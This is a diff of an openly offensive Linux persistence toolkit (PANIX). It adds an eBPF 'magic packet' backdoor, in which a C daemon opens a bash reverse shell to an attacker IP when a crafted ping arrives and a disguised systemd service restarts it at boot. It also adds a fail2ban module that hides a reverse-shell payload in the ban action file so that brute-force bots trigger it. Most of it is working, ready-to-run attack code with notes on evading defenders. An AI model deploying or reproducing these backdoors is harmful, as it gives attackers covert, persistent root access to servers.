+	sed -i "s|PANIX_MAGIC_BYTES|${magic_bytes}|" "$bpf_src"
+
+	echo "[+] Created BPF source: $bpf_src"
+
+	# ================================================================
+	# Step 6: Write the userspace watcher source
+	# ================================================================
+	# The watcher polls the pinned BPF map every 2 seconds.
+	# When it finds a non-zero IP (trigger), it:
+	#   1. Resets the map entry to 0
+	#   2. Spawns a reverse shell to the configured IP:port
+	# It runs as a daemon (forks to background).
+
+	cat > "$watcher_src" << 'WATCHER_EOF'
+// PANIX eBPF watcher — polls BPF map and spawns reverse shell on trigger
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <errno.h>
+#include <signal.h>
+#include <sys/syscall.h>
+#include <linux/bpf.h>
+#include <arpa/inet.h>
+
+#define CALLBACK_IP   "PANIX_CALLBACK_IP"
+#define CALLBACK_PORT "PANIX_CALLBACK_PORT"
+// tc pins BPF maps under /sys/fs/bpf/tc/globals/ by default
+#define MAP_PIN_PATH  "/sys/fs/bpf/tc/globals/panix_trigger_map"
+#define POLL_INTERVAL 2  // seconds
+
+// Wrapper for bpf() syscall
+static inline int bpf_sys(int cmd, union bpf_attr *attr, unsigned int size) {
+    return syscall(__NR_bpf, cmd, attr, size);
+}
+
+static int map_fd = -1;
+
+static int open_pinned_map(const char *path) {
+    union bpf_attr attr;
+    memset(&attr, 0, sizeof(attr));
+    attr.pathname = (unsigned long)path;
+    attr.bpf_fd = 0;
+    attr.file_flags = 0;
+    return bpf_sys(BPF_OBJ_GET, &attr, sizeof(attr));
+}
+
+static int map_lookup(__u32 key, __u32 *value) {
+    union bpf_attr attr;
+    memset(&attr, 0, sizeof(attr));
+    attr.map_fd = map_fd;
+    attr.key = (unsigned long)&key;
+    attr.value = (unsigned long)value;
+    return bpf_sys(BPF_MAP_LOOKUP_ELEM, &attr, sizeof(attr));
+}
+
+static int map_update(__u32 key, __u32 value) {
+    union bpf_attr attr;
+    memset(&attr, 0, sizeof(attr));
+    attr.map_fd = map_fd;
+    attr.key = (unsigned long)&key;
+    attr.value = (unsigned long)&value;
+    attr.flags = BPF_ANY;
+    return bpf_sys(BPF_MAP_UPDATE_ELEM, &attr, sizeof(attr));
+}
+
+static void spawn_shell(void) {
+    pid_t pid = fork();
+    if (pid == 0) {
+        // Child: detach from parent
+        setsid();
+        // Reopen stdin/stdout/stderr to /dev/null so bash can start
+        int devnull = open("/dev/null", O_RDWR);
+        if (devnull >= 0) {
+            dup2(devnull, 0);
+            dup2(devnull, 1);
+            dup2(devnull, 2);
+            if (devnull > 2) close(devnull);
+        }
+        // Spawn reverse shell (bash -i redirects all fds to the TCP socket)
+        execl("/bin/bash", "bash", "-c",
+              "bash -i >& /dev/tcp/" CALLBACK_IP "/" CALLBACK_PORT " 0>&1",
+              NULL);
+        _exit(1);
+    }
+}
+
+static volatile int running = 1;
+
+static void handle_signal(int sig) {
+    (void)sig;
+    running = 0;
+}
+
+int main(void) {
+    // Daemonize
+    pid_t pid = fork();
+    if (pid < 0) return 1;
+    if (pid > 0) {
+        // Parent: write PID file and exit
+        FILE *pf = fopen("PANIX_PID_FILE", "w");
+        if (pf) { fprintf(pf, "%d\n", pid); fclose(pf); }
+        return 0;
+    }
+
+    // Child: become session leader
+    setsid();
+    // Redirect stdin/stdout/stderr to /dev/null
+    int devnull = open("/dev/null", O_RDWR);
+    if (devnull >= 0) {
+        dup2(devnull, 0);
+        dup2(devnull, 1);
+        dup2(devnull, 2);
+        if (devnull > 2) close(devnull);
+    }
+
+    signal(SIGTERM, handle_signal);
+    signal(SIGINT, handle_signal);
+
+    // Wait for the pinned map to appear (tc might still be loading)
+    int retries = 30;
+    while (retries-- > 0) {
+        map_fd = open_pinned_map(MAP_PIN_PATH);
+        if (map_fd >= 0) break;
+        sleep(1);
+    }
+
+    if (map_fd < 0) return 1;
+
+    // Poll loop
+    while (running) {
+        __u32 key = 0;
+        __u32 trigger_ip = 0;
+
+        if (map_lookup(key, &trigger_ip) == 0 && trigger_ip != 0) {
+            // Reset trigger
+            map_update(key, 0);
+            // Spawn reverse shell
+            spawn_shell();
+            // Cooldown: don't re-trigger for 30 seconds
+            sleep(30);
+        }
+
+        sleep(POLL_INTERVAL);
+    }
+
+    close(map_fd);
+    return 0;
+}
+WATCHER_EOF
+
+	# Replace placeholders
+	sed -i "s|PANIX_CALLBACK_IP|${ip}|" "$watcher_src"
+	sed -i "s|PANIX_CALLBACK_PORT|${port}|" "$watcher_src"
+	sed -i "s|PANIX_PID_FILE|${pid_file}|" "$watcher_src"
+
+	echo "[+] Created watcher source: $watcher_src"
+
+	# ================================================================
+	# Step 7: Compile the BPF program
+	# ================================================================
+
+	echo "[*] Compiling BPF TC classifier..."
+
+	# clang -target bpf does not search arch-specific include paths,
+	# so we must explicitly supply the path to asm/types.h etc.
+	local arch_includes=""
+	local gcc_triplet
+	gcc_triplet=$(gcc -dumpmachine 2>/dev/null || echo "")
+	if [[ -n "$gcc_triplet" && -d "/usr/include/$gcc_triplet" ]]; then
+		arch_includes="-I/usr/include/$gcc_triplet"
+	elif [[ -d "/usr/include/$(uname -m)-linux-gnu" ]]; then
+		arch_includes="-I/usr/include/$(uname -m)-linux-gnu"
+	fi
+
+	clang -O2 -g -target bpf $arch_includes -c "$bpf_src" -o "$bpf_obj" 2>&1
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: Failed to compile BPF program."
+		echo "    Ensure kernel headers are installed and clang supports BPF target."
+		exit 1
+	fi
+	echo "[+] Compiled BPF object: $bpf_obj"
+
+	# ================================================================
+	# Step 8: Compile the userspace watcher
+	# ================================================================
+
+	echo "[*] Compiling userspace watcher..."
+	"$compiler" -O2 -o "$watcher_bin" "$watcher_src" 2>&1
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: Failed to compile userspace watcher."
+		exit 1
+	fi
+	chmod 0755 "$watcher_bin"
+	echo "[+] Compiled watcher: $watcher_bin"
+
+	# ================================================================
+	# Step 9: Load BPF program with tc (LOLBin)
+	# ================================================================
+
+	echo "[*] Loading BPF classifier with tc..."
+
+	# Add clsact qdisc if not present
+	tc qdisc show dev "$iface" 2>/dev/null | grep -q clsact || {
+		tc qdisc add dev "$iface" clsact 2>&1
+		if [[ $? -ne 0 ]]; then
+			echo "[-] Error: Failed to add clsact qdisc to $iface."
+			exit 1
+		fi
+	}
+
+	# Remove any existing PANIX filter
+	tc filter del dev "$iface" ingress 2>/dev/null
+
+	# Attach the BPF classifier to ingress
+	tc filter add dev "$iface" ingress bpf da obj "$bpf_obj" sec classifier 2>&1
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: Failed to load BPF classifier with tc."
+		echo "    Ensure your kernel supports BPF TC classifiers."
+		exit 1
+	fi
+	echo "[+] BPF classifier loaded on $iface (ingress)"
+
+	# ================================================================
+	# Step 10: Start the userspace watcher
+	# ================================================================
+
+	echo "[*] Starting userspace watcher..."
+
+	# Kill any existing watcher
+	if [[ -f "$pid_file" ]]; then
+		local old_pid
+		old_pid=$(cat "$pid_file" 2>/dev/null)
+		if [[ -n "$old_pid" ]] && kill -0 "$old_pid" 2>/dev/null; then
+			kill "$old_pid" 2>/dev/null
+			sleep 1
+		fi
+	fi
+
+	"$watcher_bin"
+	sleep 1
+
+	if [[ -f "$pid_file" ]]; then
+		local watcher_pid
+		watcher_pid=$(cat "$pid_file")
+		if kill -0 "$watcher_pid" 2>/dev/null; then
+			echo "[+] Watcher running (PID: $watcher_pid)"
+		else
+			echo "[!] WARNING: Watcher process not running."
+		fi
+	else
+		echo "[!] WARNING: Watcher PID file not created."
+	fi
+
+	# ================================================================
+	# Step 11: Write marker file for revert
+	# ================================================================
+
+	cat > "$marker_file" << EOF
+# PANIX eBPF persistence marker
+iface=${iface}
+bpf_obj=${bpf_obj}
+watcher_bin=${watcher_bin}
+pid_file=${pid_file}
+bpf_pin_dir=${bpf_pin_dir}
+callback_ip=${ip}
+callback_port=${port}
+magic=${magic_hex}
+persistence=${persistence}
+EOF
+
+	# ================================================================
+	# Step 12: Optional boot persistence via systemd
+	# ================================================================
+
+	if [[ $persistence -eq 1 ]]; then
+		echo ""
+		echo "[*] Setting up boot persistence via systemd..."
+
+		local service_name="panix-ebpf-loader"
+		local service_file="/etc/systemd/system/${service_name}.service"
+		local loader_script="${install_dir}/loader.sh"
+
+		# Create a loader script that re-attaches the BPF program and starts the watcher
+		cat > "$loader_script" << LOADER_EOF
+#!/bin/bash
+# PANIX eBPF loader — re-attaches BPF classifier and starts watcher on boot
+
+IFACE="${iface}"
+BPF_OBJ="${bpf_obj}"
+WATCHER="${watcher_bin}"
+
+# Ensure BPF filesystem is mounted
+if ! mount | grep -q "type bpf"; then
+    mount -t bpf bpf /sys/fs/bpf 2>/dev/null
+fi
+
+# Wait for interface to be ready
+for i in \$(seq 1 30); do
+    if ip link show "\$IFACE" &>/dev/null; then
+        break
+    fi
+    sleep 1
+done
+
+# Attach BPF classifier
+tc qdisc show dev "\$IFACE" 2>/dev/null | grep -q clsact || tc qdisc add dev "\$IFACE" clsact 2>/dev/null
+tc filter del dev "\$IFACE" ingress 2>/dev/null
+tc filter add dev "\$IFACE" ingress bpf da obj "\$BPF_OBJ" sec classifier 2>/dev/null
+
+# Start watcher
+"\$WATCHER"
+LOADER_EOF
+
+		chmod 0755 "$loader_script"
+		echo "[+] Created loader script: $loader_script"
+
+		# Create systemd service
+		cat > "$service_file" << SVCEOF
+[Unit]
+Description=BPF Packet Filter Service
+After=network-online.target
+Wants=network-online.target
+
+[Service]
+Type=oneshot
+ExecStart=${loader_script}
+RemainAfterExit=yes
+
+[Install]
+WantedBy=multi-user.target
+SVCEOF
+
+		chmod 0644 "$service_file"
+		echo "[+] Created systemd service: $service_file"
+
+		systemctl daemon-reload
+		systemctl enable "${service_name}.service" &>/dev/null
+		echo "[+] Enabled ${service_name}.service for boot"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] eBPF magic packet backdoor deployed!"
+	echo ""
+	echo "[*] NOTE: This is an educational module showcasing eBPF's potential"
+	echo "    for persistence techniques. It demonstrates how eBPF TC classifiers"
+	echo "    can be used for covert network-triggered execution."
+	echo ""
+	echo "[*] Interface:     $iface"
+	echo "[*] BPF object:    $bpf_obj"
+	echo "[*] Watcher:       $watcher_bin"
+	echo "[*] Callback:      $ip:$port"
+	echo "[*] Magic pattern: $magic_hex"
+	echo "[*] BPF map pin:   $bpf_pin_dir/panix_trigger_map"
+	echo ""
+	if [[ $persistence -eq 1 ]]; then
+		echo "[*] Boot persistence: ENABLED (systemd service)"
+		echo "[*] Service: $service_file"
+	else
+		echo "[*] Boot persistence: DISABLED"
+		echo "[!] The BPF program and watcher do NOT survive reboots."
+		echo "[!] Add --persistence to create a systemd service for boot persistence."
+	fi
+	echo ""
+	echo "[*] Trigger from attacker machine:"
+	echo "    ping -c 1 -p $magic_hex <target_ip>"
+	echo ""
+	echo "[*] After triggering, there is a 30-second cooldown before the"
+	echo "    watcher accepts the next magic packet. This prevents rapid"
+	echo "    re-triggering from duplicate or repeated pings."
+	echo ""
+	echo "[*] Stealth properties:"
+	echo "    - No listening ports (invisible to netstat/ss)"
+	echo "    - BPF runs in kernel space (no process for detection logic)"
+	echo "    - tc filter is rarely audited by defenders"
+	echo "    - Triggered by a normal-looking ICMP ping"
+	echo ""
+	echo "[*] To verify BPF is loaded:"
+	echo "    tc filter show dev $iface ingress"
+}
+
+# Revert Module: revert_ebpf.sh
+revert_ebpf() {
+	usage_revert_ebpf() {
+		echo "Usage: ./panix.sh --revert ebpf"
+		echo "Reverts any changes made by the setup_ebpf module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local install_dir="/usr/local/lib/.panix-ebpf"
+	local marker_file="${install_dir}/.panix_ebpf_marker"
+	# tc pins BPF maps under /sys/fs/bpf/tc/globals/ by default
+	local bpf_pin_dir="/sys/fs/bpf/tc/globals"
+	local service_name="panix-ebpf-loader"
+	local service_file="/etc/systemd/system/${service_name}.service"
+
+	# ================================================================
+	# Step 1: Read marker file for deployment details
+	# ================================================================
+
+	local iface=""
+	local pid_file=""
+
+	if [[ -f "$marker_file" ]]; then
+		while IFS='=' read -r key value; do
+			case "$key" in
+				iface) iface="$value" ;;
+				pid_file) pid_file="$value" ;;
+			esac
+		done < <(grep -v '^#' "$marker_file")
+	fi
+
+	# ================================================================
+	# Step 2: Stop the userspace watcher
+	# ================================================================
+
+	# Try marker-based PID file first
+	if [[ -n "$pid_file" && -f "$pid_file" ]]; then
+		local watcher_pid
+		watcher_pid=$(cat "$pid_file" 2>/dev/null)
+		if [[ -n "$watcher_pid" ]] && kill -0 "$watcher_pid" 2>/dev/null; then
+			kill "$watcher_pid" 2>/dev/null
+			sleep 1
+			echo "[+] Stopped watcher process (PID: $watcher_pid)"
+			found=1
+		fi
+		rm -f "$pid_file"
+	fi
+
+	# Also try to find and kill by name
+	local pids
+	pids=$(pgrep -f "panix_watcher" 2>/dev/null)
+	if [[ -n "$pids" ]]; then
+		echo "$pids" | xargs kill 2>/dev/null
+		sleep 1
+		echo "[+] Stopped panix_watcher process(es)"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove TC BPF filter
+	# ================================================================
+
+	if [[ -n "$iface" ]] && ip link show "$iface" &>/dev/null; then
+		if tc filter show dev "$iface" ingress 2>/dev/null | grep -q bpf; then
+			tc filter del dev "$iface" ingress 2>/dev/null
+			echo "[+] Removed TC BPF filter from $iface"
+			found=1
+		fi
+
+		# Remove clsact qdisc if no other filters remain
+		if ! tc filter show dev "$iface" ingress 2>/dev/null | grep -q .; then
+			tc qdisc del dev "$iface" clsact 2>/dev/null
+			echo "[+] Removed clsact qdisc from $iface"
+		fi
+	else
+		# Scan all interfaces for PANIX BPF filters
+		for iface_candidate in $(ip -o link show 2>/dev/null | awk -F': ' '{print $2}'); do
+			if tc filter show dev "$iface_candidate" ingress 2>/dev/null | grep -q bpf; then
+				tc filter del dev "$iface_candidate" ingress 2>/dev/null
+				echo "[+] Removed TC BPF filter from $iface_candidate"
+				found=1
+
+				if ! tc filter show dev "$iface_candidate" ingress 2>/dev/null | grep -q .; then
+					tc qdisc del dev "$iface_candidate" clsact 2>/dev/null
+					echo "[+] Removed clsact qdisc from $iface_candidate"
+				fi
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Step 4: Remove pinned BPF maps
+	# ================================================================
+
+	# Remove the specific pinned map file (don't remove the whole tc/globals dir)
+	local map_pin="${bpf_pin_dir}/panix_trigger_map"
+	if [[ -e "$map_pin" ]]; then
+		rm -f "$map_pin"
+		echo "[+] Removed pinned BPF map: $map_pin"
+		found=1
+	fi
+
+	# Also clean up legacy pin dir if it exists
+	if [[ -d "/sys/fs/bpf/panix" ]]; then
+		rm -rf "/sys/fs/bpf/panix"
+		echo "[+] Removed legacy BPF pin directory: /sys/fs/bpf/panix"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 5: Remove systemd service (if --persistence was used)
+	# ================================================================
+
+	if [[ -f "$service_file" ]]; then
+		systemctl stop "${service_name}.service" 2>/dev/null
+		systemctl disable "${service_name}.service" 2>/dev/null
+		rm -f "$service_file"
+		systemctl daemon-reload
+		echo "[+] Removed systemd service: $service_file"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 6: Remove installed files
+	# ================================================================
+
+	if [[ -d "$install_dir" ]]; then
+		rm -rf "$install_dir"
+		echo "[+] Removed install directory: $install_dir"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX eBPF persistence artifacts found."
+	else
+		echo "[+] eBPF magic packet backdoor reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_fail2ban.sh
+setup_fail2ban() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# fail2ban action injection persistence.
+	#
+	# Creates a custom fail2ban action and jail that fires the payload
+	# every time fail2ban bans an IP address (e.g. SSH brute-force).
+	#
+	# This is ATTACK-TRIGGERED persistence:
+	#   - Internet-facing servers receive constant SSH brute-force
+	#   - Bots scanning SSH ensure the payload fires regularly
+	#   - The attacker doesn't need to trigger it manually
+	#   - Self-sustaining: as long as the server is online, bots feed it
+	#
+	# How it works:
+	#   - fail2ban watches log files for authentication failures
+	#   - When maxretry is exceeded, it executes the action's actionban
+	#   - Our custom action forks the payload in actionban
+	#   - The ban still works normally (no interference with fail2ban)
+	#
+	# Defenders treat fail2ban as a DEFENSIVE tool and almost never
+	# audit its action files for persistence.
+	#
+	# Root only: fail2ban config is root-owned.
+	#
+	# Cross-distro: any system with fail2ban.
+	# Requires: fail2ban installed and running.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_fail2ban() {
+		echo "Usage: ./panix.sh --fail2ban [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --fail2ban --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --fail2ban --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: automatic (bots brute-force SSH constantly)"
+				echo "Manual:  fail2ban-client set panix-notify banip 1.2.3.4"
+				exit 0
+				;;
+			--help|-h )
+				usage_fail2ban
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --fail2ban: $1"
+				echo "Try './panix.sh --fail2ban --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: --fail2ban requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --fail2ban --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify fail2ban is installed
+	# ================================================================
+
+	if ! command -v fail2ban-client &>/dev/null; then
+		echo "[-] Error: fail2ban is not installed."
+		echo ""
+		echo "[*] To install fail2ban:"
+		echo "    Debian/Ubuntu: sudo apt install fail2ban"
+		echo "    RHEL/CentOS:   sudo yum install epel-release && sudo yum install fail2ban"
+		echo "    Fedora:        sudo dnf install fail2ban"
+		echo "    Arch:          sudo pacman -S fail2ban"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 2: Find fail2ban action directory
+	# ================================================================
+
+	local f2b_action_dir=""
+
+	for d in /etc/fail2ban/action.d; do
+		if [[ -d "$d" ]]; then
+			f2b_action_dir="$d"
+			break
+		fi
+	done
+
+	if [[ -z "$f2b_action_dir" ]]; then
+		echo "[-] Error: /etc/fail2ban/action.d/ not found."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 3: Create payload script
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.f2b-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# fail2ban notification helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_f2b_lf="/tmp/.f2b-notify.lock"
+_f2b_cd=30
+if [ -f "\$_f2b_lf" ]; then
+    _f2b_lt=\$(stat -c %Y "\$_f2b_lf" 2>/dev/null || echo 0)
+    _f2b_now=\$(date +%s)
+    if [ \$((_f2b_now - _f2b_lt)) -lt \$_f2b_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_f2b_lf" 2>/dev/null
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# fail2ban notification helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_f2b_lf="/tmp/.f2b-notify.lock"
+_f2b_cd=30
+if [ -f "\$_f2b_lf" ]; then
+    _f2b_lt=\$(stat -c %Y "\$_f2b_lf" 2>/dev/null || echo 0)
+    _f2b_now=\$(date +%s)
+    if [ \$((_f2b_now - _f2b_lt)) -lt \$_f2b_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_f2b_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 5: Detect active banaction and inject into it
+	# ================================================================
+	#
+	# Instead of creating a separate action/jail (which requires
+	# unreliable config-level action chaining), we inject our payload
+	# directly into the existing banaction's actionban line.
+	#
+	# fail2ban's actionban is a shell command. Multiple continuation
+	# lines (indented) are executed as separate commands. By appending
+	# our payload line to the existing actionban, it fires alongside
+	# the original ban command (iptables, nftables, etc.) for EVERY
+	# jail that uses this banaction.
+	#
+	# This is the most reliable approach:
+	#   - No config merging issues
+	#   - No new action/jail files to discover
+	#   - Fires for ALL jails using the default banaction
+	#   - Payload is hidden inside an existing, legitimate action file
+
+	# Detect the active banaction
+	local banaction=""
+
+	# Method 1: ask fail2ban directly (when supported)
+	if command -v fail2ban-client &>/dev/null; then
+		for jail in sshd ssh; do
+			local candidate
+			candidate=$(fail2ban-client get "$jail" banaction 2>/dev/null | tr -d '[:space:]')
+			if [[ -n "$candidate" && "$candidate" != *Invalid* && -f "${f2b_action_dir}/${candidate}.conf" ]]; then
+				banaction="$candidate"
+				break
+			fi
+		done
+		if [[ -z "$banaction" ]]; then
+			candidate=$(fail2ban-client get defaults banaction 2>/dev/null | tr -d '[:space:]')
+			if [[ -n "$candidate" && "$candidate" != *Invalid* && -f "${f2b_action_dir}/${candidate}.conf" ]]; then
+				banaction="$candidate"
+			fi
+		fi
+	fi
+
+	# Method 2: parse config files
+	if [[ -z "$banaction" ]]; then
+		# Check jail.local, jail.d/*.conf, then jail.conf for banaction
+		for cfg in /etc/fail2ban/jail.local /etc/fail2ban/jail.d/*.conf /etc/fail2ban/jail.conf; do
+			if [[ -f "$cfg" ]]; then
+				local found_ba
+				found_ba=$(grep -E '^\s*banaction\s*=' "$cfg" 2>/dev/null | tail -1 | sed 's/.*=\s*//' | tr -d ' ')
+				if [[ -n "$found_ba" ]]; then
+					banaction="$found_ba"
+					break
+				fi
+			fi
+		done
+	fi
+
+	# Method 3: auto-detect from common action files
+	if [[ -z "$banaction" ]]; then
+		if [[ -f "${f2b_action_dir}/iptables-multiport.conf" ]]; then
+			banaction="iptables-multiport"
+		elif [[ -f "${f2b_action_dir}/nftables-multiport.conf" ]]; then
+			banaction="nftables-multiport"
+		elif [[ -f "${f2b_action_dir}/firewallcmd-ipset.conf" ]]; then
+			banaction="firewallcmd-ipset"
+		fi
+	fi
+
+	if [[ -z "$banaction" ]]; then
+		echo "[-] Error: Could not detect the active banaction."
+		echo "    Check your fail2ban config: grep banaction /etc/fail2ban/jail.conf"
+		exit 1
+	fi
+
+	echo "[*] Detected banaction: $banaction"
+
+	local banaction_file="${f2b_action_dir}/${banaction}.conf"
+
+	if [[ ! -f "$banaction_file" ]]; then
+		echo "[-] Error: Banaction file not found: $banaction_file"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 6: Inject payload into the banaction's actionban
+	# ================================================================
+	#
+	# We append a continuation line after the actionban directive.
+	# In fail2ban, indented continuation lines under actionban are
+	# executed as additional shell commands after the main command.
+	# The original ban command (iptables/nftables) runs first,
+	# then our payload forks in the background.
+
+	if grep -q "# PANIX" "$banaction_file" 2>/dev/null; then
+		echo "[!] Already injected into $banaction_file - skipping."
+	else
+		# Backup the original
+		cp -p "$banaction_file" "${banaction_file}.panix.bak"
+		echo "[*] Backed up $banaction_file -> ${banaction_file}.panix.bak"
+
+		# Find the actionban line and append our payload as a continuation line.
+		# The continuation line must be indented (fail2ban uses configparser).
+		# We insert AFTER the actionban line (and any existing continuations).
+		#
+		# Strategy: find the last continuation line of actionban, then insert after it.
+		local actionban_line
+		actionban_line=$(grep -nE '^\s*actionban\s*=' "$banaction_file" | head -1 | cut -d: -f1)
+
+		if [[ -z "$actionban_line" ]]; then
+			echo "[-] Error: No actionban directive found in $banaction_file."
+			exit 1
+		fi
+
+		# Find the end of the actionban value (continuation lines are indented)
+		local total_lines
+		total_lines=$(wc -l < "$banaction_file")
+		local insert_after=$actionban_line
+
+		# Walk forward from actionban line to find end of continuation
+		local next_line=$((actionban_line + 1))
+		while [[ $next_line -le $total_lines ]]; do
+			local line_content
+			line_content=$(sed -n "${next_line}p" "$banaction_file")
+			# Continuation lines start with whitespace (and are not empty/comment)
+			if echo "$line_content" | grep -qE '^\s+\S'; then
+				insert_after=$next_line
+				next_line=$((next_line + 1))
+			else
+				break
+			fi
+		done
+
+		# Insert our payload line after the last actionban continuation line
+		sed -i "${insert_after}a\\
+            (nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &) 2>/dev/null # PANIX" "$banaction_file"
+
+		echo "[+] Injected payload into actionban in: $banaction_file"
+		echo "    -> Fires on EVERY ban from ANY jail using '${banaction}'."
+	fi
+
+	# ================================================================
+	# Step 7: Reload fail2ban
+	# ================================================================
+
+	if systemctl is-active fail2ban &>/dev/null; then
+		fail2ban-client reload 2>/dev/null
+		echo "[+] Reloaded fail2ban configuration."
+
+		local active_jails
+		active_jails=$(fail2ban-client status 2>/dev/null | grep "Jail list:" | sed 's/.*Jail list:\s*//' | tr ',' '\n' | tr -d ' ')
+		if [[ -n "$active_jails" ]]; then
+			echo "[+] Active jails: $(echo "$active_jails" | tr '\n' ', ' | sed 's/,$//')"
+			echo "    -> ALL of them now fire our payload on every ban."
+		fi
+	else
+		echo "[!] Warning: fail2ban is not running."
+		echo "    Start it with: sudo systemctl start fail2ban"
+		echo "    Enable on boot: sudo systemctl enable fail2ban"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] fail2ban action persistence established!"
+	echo "[*] Injected into: $banaction_file (banaction: $banaction)"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[!] IMPORTANT: This is ATTACK-TRIGGERED persistence."
+	echo "    The payload fires every time ANY fail2ban jail bans an IP."
+	echo "    Internet-facing servers get constant SSH brute-force from bots,"
+	echo "    so the payload fires regularly WITHOUT attacker interaction."
+	echo ""
+	echo "[*] Trigger: automatic (any ban event in ANY jail - sshd, apache, etc.)"
+	echo ""
+	echo "[*] Manual trigger for testing (use any existing jail):"
+	echo "    sudo fail2ban-client set sshd banip 1.2.3.4"
+	echo ""
+	echo "[*] Verify active jails:"
+	echo "    sudo fail2ban-client status"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (fail2ban auto-starts, config persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders treat fail2ban as a DEFENSIVE tool"
+	echo "    - action.d/ directory is almost never audited"
+	echo "    - Custom jails in jail.d/ blend with legitimate config"
+	echo "    - The action name 'notify-security' looks legitimate"
+	echo ""
+	echo "[*] Self-sustaining:"
+	echo "    - Bots scan SSH 24/7 on internet-facing servers"
+	echo "    - Each failed login attempt feeds the fail2ban jail"
+	echo "    - After maxretry failures, the payload fires via ANY jail"
+	echo "    - The attacker never needs to trigger it manually"
+	echo ""
+	echo "[*] How it works:"
+	echo "    - Payload injected into the actionban of '${banaction}' action"
+	echo "    - Every ban from ANY jail using this banaction fires our payload"
+	echo "    - Original ban action (iptables/nftables) runs first, then ours"
+	echo "    - No new files in jail.d/ - hidden inside existing action file"
+	echo "    - Backup at: ${banaction_file}.panix.bak"
+}
+
+# Revert Module: revert_fail2ban.sh
+revert_fail2ban() {
+	usage_revert_fail2ban() {
+		echo "Usage: ./panix.sh --revert fail2ban"
+		echo "Reverts any changes made by the setup_fail2ban module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Restore injected banaction files from backup
+	# ================================================================
+
+	for action_file in /etc/fail2ban/action.d/*.conf; do
+		[[ -f "$action_file" ]] || continue
+
+		if grep -q "# PANIX" "$action_file" 2>/dev/null; then
